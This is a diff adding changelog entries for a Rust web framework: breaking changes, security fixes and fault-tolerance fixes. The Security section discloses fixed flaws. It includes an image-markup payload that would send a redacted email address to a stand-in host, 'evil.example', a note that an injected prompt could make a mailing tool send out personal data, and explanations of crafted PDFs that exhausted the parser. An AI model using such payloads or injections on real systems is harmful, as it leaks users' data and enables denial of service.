@@ -485,6 +485,44 @@ All notable changes to this project are documented here. The format follows
   them and the routes' JSON schemas to nested classified types.
 
 ### Changed
+- **Breaking:** LLM (Anthropic): a conversation run on behalf of a caller without a tenant
+  (`Chat::on_behalf_of`, also an agent run for a principal) is no longer cached up to its last turn
+  unless `llm.models.<name>.cache` is set explicitly, as already for tenants: the provider's cache
+  is shared by all requests under one API key, so a cache hit could confirm another user's exact
+  guess of a recent conversation. The system prompt and tools are still cached, and so are
+  conversations without a caller or tenant (jobs).
+- **Breaking:** `[mcp_clients]` and `[a2a_clients]` without `roles`, `as_user` or `any_caller =
+  true` now refuse to start in prod whenever callers can have a tenant, not only with
+  `auth.oidc.tenant_claim`. The tenant sources are a `tenant_claim` of any
+  `[auth.oidc.issuers.<name>]`, a `tenant` of an API key or mTLS client in the configuration, and
+  `[auth.api_keys] enabled = true` (keys issued at runtime may carry a tenant). The error names the
+  settings found. Dev and test only warn, as before.
+- **Breaking:** Redis: in prod the Redis idempotency store (`http.idempotency.store = "redis"`)
+  needs `app.store_secret` (start error, naming the setting; `app.allow_store_without_secret =
+  true` opts out with a warning). Redis caches (`#[cached(store = "redis")]`) without it do not
+  stop the start but stay off: every call computes its value, and an error naming
+  `app.store_secret` is logged at most every 30 seconds per cache. A secret that is set but shorter
+  than 32 bytes stops the start. Values and records written before this release are not read
+  (a cache miss, a free Idempotency-Key).
+- **Breaking:** OIDC: a string claim is split on spaces only when it is a scope claim (`scope` or
+  `scp`, also nested such as `ext.scope`). A string `roles_claim` is one role, a string
+  `permissions_claim` other than `scope`/`scp` is one permission, and `role_mapping` keys match the
+  whole value. Arrays are read as before. Identity providers that send several roles as one
+  space-separated string must send an array.
+- **Breaking:** `phurax::ai::ToolRegistration` has a new field `outbound` (set by the new
+  `#[tool(outbound)]` option). Code that builds a `ToolRegistration` by hand needs `outbound:
+  false` for the previous behaviour.
+- HTTP/3: response data a client has not acknowledged is bounded to 2 MiB per connection (quinn's
+  default was 10 MB), so one connection moves at most 2 MiB per round trip (about 160 Mbit/s at
+  100 ms). QUIC `DATAGRAM` frames are refused without WebTransport (the peer gets a protocol
+  violation); with WebTransport, datagrams are buffered up to 64 KiB per connection in each
+  direction (was 1.25 MB in, 1 MiB out), the oldest dropped first.
+- **Breaking:** `cargo-phurax pki`: the `.dockerignore` check reads patterns in a stricter Docker
+  dialect. Lines that Docker's Go-regexp reading matches differently from a glob (a class that can
+  match `/` such as `[^c]`, `\` before a letter or digit, a trailing `\`, `^` outside a class, `*`
+  or `?` inside a class) are no longer compiled: they never count as excluding a key and always as
+  including it again. A `.dockerignore` that relied on such a line to exclude the keys is now
+  refused; write the line without these forms (e.g. `pki/ca.key`).
 - **Breaking:** OIDC: outside dev/test the `oidc` extension no longer starts while a provider's
   ID-token check is off only because `id_token_clients` is unset (no `[auth.session]` login client
   as default, and always for `[auth.oidc.issuers.<name>]`): an ID token of an app registered with
@@ -851,6 +889,104 @@ All notable changes to this project are documented here. The format follows
 - `cargo-phurax` runs as `cargo-phurax <command>` as well as `cargo phurax <command>`.
 
 ### Security
+- REST client: the `base_url` of a named client is trusted by origin (scheme, host and port), no
+  longer by host name. With `allowed_hosts` covering the base host, absolute URLs and redirects to
+  another port or scheme of that host skipped the address check (e.g.
+  `https://payments.internal:9000/` next to a base URL on `:8443`); they are now checked like any
+  other host, and a redirect from the base origin to another port or scheme of its host is refused
+  (`400`) – request that URL directly or point `base_url` at it.
+- `#[derive(Entity)]`: `#[tenant(...)]` or `#[tenant = ...]` (and the same forms of `#[id]`) were
+  ignored, which made a tenant-scoped entity `Unscoped`, without a tenant filter. They are now a
+  compile error, and so are `#[id]`/`#[tenant]` on the struct and `#[entity(...)]` on a field.
+- Logging: `RUST_LOG` no longer silences the audit trail and security events. It replaced the whole
+  filter, including `phurax::audit=info` and `phurax::security_events=info`, also for the OTLP log
+  export; both stay at `info` on top of `RUST_LOG` now, unless `RUST_LOG` names such a target
+  itself.
+- OIDC: a string in `roles_claim` is one role. It was split on spaces, so a role or group named
+  `Billing admin` granted `admin`. Only scope claims (`scope`, `scp`) are read as space-separated
+  lists; a string in any other `permissions_claim` is one permission, and `role_mapping` keys match
+  the whole value.
+- HTTP/3: QUIC `DATAGRAM` frames are refused unless WebTransport is on; before, quinn's default
+  buffered up to 1.25 MB of them per connection that nothing read, on top of the documented 2 MiB
+  receive window. With WebTransport, unread datagrams are kept up to 64 KiB per connection (oldest
+  dropped first), and outgoing ones up to 64 KiB. Response data a client has not acknowledged is
+  bounded to 2 MiB per connection (quinn's default: 10 MB); one connection moves at most 2 MiB per
+  round trip.
+- Client address behind `http.rate_limit.trusted_proxies`: RFC 7239 `Forwarded: for=` is read like
+  `X-Forwarded-For` (right to left, while the hops are trusted proxies). Before, only
+  `X-Forwarded-For` was read, so behind a proxy that writes only `Forwarded` and passes the
+  client's `X-Forwarded-For` on, the client chose its own address for the per-IP rate limit,
+  WebSocket connection shares, idempotency and endpoint rate-limit scopes and audit logs. If both
+  headers name a client and disagree (a proxy wrote one and passed the client's other one on),
+  the address is the proxy's.
+- WebSocket tickets (memory store): `max_tickets` accounts holding one unused ticket each no
+  longer lock out everyone else. An account without an unused ticket now always gets one; when
+  the store is full and every account holds about the same, the ticket that expires first ends
+  (and the per-account counts give up the one that expires first among those holding the
+  fewest). An account that already holds one still gets `503` in that case.
+- Redis: `#[cached(store = "redis")]` values and the records of the Redis idempotency store
+  (`http.idempotency.store = "redis"`) are sealed like sessions: bound to `app.namespace` and the
+  key, and with `app.store_secret` an HMAC-SHA256. A value a Redis writer without the secret
+  planted under the (publicly computable) key, one moved from another key and one from before this
+  release is no longer served or replayed: a cache entry counts as a miss, an idempotency record as
+  a free key (the request runs). In prod the Redis idempotency store needs `app.store_secret`
+  (start error; `app.allow_store_without_secret = true` opts out). Redis caches without it stay off
+  (every call computes, an error naming the setting is logged). Setting or changing the secret
+  empties the caches and frees the kept Idempotency-Keys.
+- MCP: a streamed tool call (SSE, with a `progressToken` or a tool that asks the client) stops when
+  the client disconnects, and runs at most `http.request_timeout_secs` like a plain call. Time
+  spent waiting for the client's answers to elicitation or sampling requests does not count.
+  Before, the call ran on in the background after the response stream started, past the request
+  timeout and the load shedder. A call that runs out of time ends its stream with the JSON-RPC
+  error "the tool call took too long".
+- Agents: `#[tool(outbound)]` declares a local tool that sends its arguments out of the
+  application (email, chat, webhook). Its arguments are treated like those of a remote MCP tool:
+  personal data stays a placeholder (`[EMAIL_1]`), and they pass `[llm] answer_guard` (secrets and
+  personal data the model added are withheld, or with `block` the call is refused). Before, every
+  local tool got the caller's personal data back, so an injected prompt could make a mailing tool
+  send it out. Other local tools are unchanged. `ToolRegistration` gains the field `outbound`.
+- LLM: `Redaction::restore_json` now follows markup across strings: a placeholder in a string that
+  continues an HTML tag, a Markdown or `<…>` link destination or a `<style>`/`<script>` element
+  left open by the strings before it stays a placeholder, as it does when the same text is one
+  string. Before, a space between the strings let the value be put back into an image URL
+  (`["<img src=\"https://evil.example/? ", "[EMAIL_1]\">"]`). Markup left open for more than
+  16 KiB keeps every placeholder after it.
+- LLM: the answer guard now withholds OpenPGP private keys (`-----BEGIN PGP PRIVATE KEY
+  BLOCK-----`), also in streams, as it does PEM private keys.
+- LLM: the image guard reads a `data:` URL as a browser does, without tabs: `data:image/\tsvg+xml`
+  (or `&Tab;`) is withheld like any SVG data URL.
+- Knowledge: the PDF checks now read font names the way pdf-extract does. pdf-extract decodes a
+  name that starts with a UTF-16 byte order mark (`/#FE#FF#00T#00y#00p#00e#000` is `Type0`), the
+  checks compared the raw bytes, so a Type0 font or a `/FontFile3` CFF program named so was built
+  by the parser but never charged: a 25 KB PDF took about 300 MB while reading and a 7 KB one kept
+  the parser busy for seconds within the work budget. `/Subtype`, a CFF program's `/Subtype` and
+  the `/BaseFont` of a core font are now compared decoded; such files are refused (or read) like
+  their plainly named equivalents.
+- Knowledge: the PDF checks now find a stream's cost where lopdf reads it. A page's `/Contents`
+  array, a colour profile, a font program or a function may name an object that is only a reference
+  to the stream (`6 0 R`, object 6 being `7 0 R`); the checks looked the cost up under the first id
+  and charged nothing for a page listing (lopdf inflated it at every listing: seconds of CPU from a
+  2 KB file) and only the compressed bytes for a profile (about 33 MB of memory per `q` charged at
+  32 KB). Every lookup now follows the chain, a stream used twice by one colour space (ICC alternate
+  and tint function) is charged twice, and each page's `/MediaBox` (inherited) and `/ArtBox`, which
+  pdf-extract converts on every page, are charged per page.
+- Knowledge: the PDF load preflight now treats objects of the same number as lopdf does: lopdf keeps
+  the last one (an object stream it cannot read replaces nothing) and copies that object's data once
+  for every entry of that number that had none; the preflight charged each entry by its own
+  `/Length`, so 64 entries were charged one copy and lopdf made 64.
+- `cargo-phurax pki`: the `.dockerignore` check no longer trusts lines that Docker (which reads a
+  pattern as a Go regexp) matches differently from a glob: a class that can match `/` (`[^x]`), a
+  backslash before a letter or digit (`\a`, `\d`), a trailing backslash, `^` outside a class, or
+  `*` and `?` inside a class. Such a line never counts as excluding a key and always as including
+  it again, so `/pki/` with `!pki[^x]ca.key`, or `pki/c\a.key`, is refused instead of reported as
+  safe.
+- `cargo-phurax pki issue` warns about a CA key of unknown origin outside a git work tree as well:
+  one inside a Cargo project (it may have come with a downloaded source archive) and, anywhere, one
+  that other users can read (`pki ca` writes it with mode 600).
+- `cargo-phurax api-diff` writes the baseline's `profile` with control characters as visible
+  escapes, and `--format json` writes DEL, C1 controls, line separators and bidi marks as `\u`
+  escapes; the terminal summaries of `threat-model` and `data-map` escape what the application
+  reports.
 - Passkeys: a running passkey session now ends once the identity-provider login behind it is older
   than `auth.passkeys.snapshot_max_age_secs`, like an expired session; before, the age was checked
   only at the passkey login, so with `auth.session.max_age_secs` above it a session kept the old
@@ -2066,6 +2202,17 @@ All notable changes to this project are documented here. The format follows
   against its SHA-256.
 
 ### Fixed
+- Fault tolerance: constraint and data errors of SQL Server (547, 515, 2628/8152, 245, 8114,
+  241/242, overflows, division by zero), Oracle (ORA-02291/02292, ORA-01400/01407, ORA-02290,
+  ORA-12899, ORA-01438, ORA-01722, date conversion errors, ORA-01476), MongoDB (121 document
+  validation, 10334 document too large) and Cassandra (`Invalid`, values that do not serialize or a
+  key too long) no longer count as faults for `#[retry]` and `#[circuit_breaker]`, as SQLSTATE
+  `22`/`23` already did: a caller with bad input can no longer open a breaker shared by every
+  caller. They stay `500`s. New `phurax_mssql::is_input_error` and `phurax_oracle::is_input_error`.
+- Oracle: a panic in code run on a transaction's session (`tx.with(…)`, outbox and processed
+  stores) now drops the session from the pool at once, also with `db.reset_sessions = false` (it
+  went back to the pool with the state the code had set). The work is rolled back; `commit` then
+  fails, `rollback` succeeds.
 - Messaging: JetStream consumers (`messaging.nats.jetstream = true`) whose group and topic map to
   the same durable name (`orders.placed` and `orders_placed`, groups `x.y` and `x_y`) shared one
   durable, so one handler received the other topic's messages and the other's were never consumed.
